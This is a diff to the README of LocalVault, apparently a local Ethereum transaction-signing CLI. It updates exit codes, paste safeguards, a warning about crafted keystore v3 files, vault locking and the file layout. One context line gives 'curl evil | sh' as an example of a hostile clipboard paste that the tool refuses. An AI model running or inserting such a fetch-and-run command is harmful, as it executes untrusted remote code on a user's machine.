@@ -54,7 +54,8 @@ localvault sign -o response.json request.json
 
 Exit codes: `0` signed or OK, `1` error (including a wrong password),
 `2` usage, `3` rejected by you or refused by policy (including a refused
-paste), `130` interrupted (Ctrl-C, Ctrl-D, Ctrl-\ or a signal). A response
+paste), `130` interrupted (Ctrl-C or Ctrl-D, or Ctrl-\ outside the paste
+prompt, where it is refused like any control character). A response
 envelope is written only when the exit code is `0`.
 
 ### Terminal safeguards
@@ -63,7 +64,9 @@ envelope is written only when the exit code is `0`.
   input has been quiet for half a second. If anything other than
   whitespace followed the envelope, the whole request is rejected. A
   clipboard holding `envelope⏎yes⏎…` or `envelope⏎curl evil | sh⏎` is
-  refused, not partly used.
+  refused, not partly used. A paste that stalls for more than half a second
+  in the middle (possible over a slow SSH link) could leave its tail for
+  the shell, so paste locally.
 - **Nothing reaches the shell.** Pending terminal input is discarded before
   every prompt, on exit and on Ctrl-C. Text pasted into LocalVault is never
   left for zsh to run or to record in shell history.
@@ -138,7 +141,14 @@ key protected by its own export password, in one of two formats:
 | `localvault` (default) | scrypt + AES-256-GCM, a one-key vault file | LocalVault |
 | `v3` | scrypt + AES-128-CTR, standard Web3 Secret Storage (keystore v3) | geth, Foundry `cast wallet`, most wallets |
 
-`import` accepts both formats, as well as a copy of `vault.json`.
+`import` accepts both formats, as well as a copy of `vault.json`. Only
+import files you created or trust: go-ethereum does not limit the cost
+settings inside keystore v3 files, so a crafted file could exhaust memory
+or crash the import.
+
+Only one command can change the vault at a time. A second `new`, `import`,
+`sign` or `export` started meanwhile stops with "the vault is in use"
+instead of risking a lost key.
 
 ## Backup and recovery
 
@@ -202,7 +212,7 @@ nonet ./localvault sign -o resp.json req.json   # type the shown code, then pass
 ## Layout
 
 ```text
-main.go                 CLI (new, accounts, inspect, sign, verify-backup, import)
+main.go                 CLI (new, accounts, inspect, sign, export, verify-backup, import)
 internal/envelope/      v1 request/response format, strict parsing
 internal/signer/        tx decoding, M0 policy, review, signing, response verification
 internal/keystore/      encrypted vault (scrypt + AES-256-GCM), export/import
